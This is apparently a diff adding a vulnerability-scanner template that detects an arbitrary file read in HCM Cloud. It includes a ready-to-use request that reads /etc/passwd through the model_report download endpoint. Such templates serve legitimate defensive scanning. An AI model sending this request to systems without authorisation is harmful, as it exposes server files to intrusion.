@@ -1,0 +1,21 @@
+id: hcm-cloud-lfi
+info:
+  name: HCM Cloud - Arbitrary File Read
+  severity: high
+  tags:
+  - hcm-cloud
+  - lfi
+  - hcm
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/model_report/file/download?index=/&ext=/etc/passwd'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - regex('root:.*:0:0:', body)
+    - contains(content_type, "application/octet-stream")
+    - status_code == 200
+    condition: and
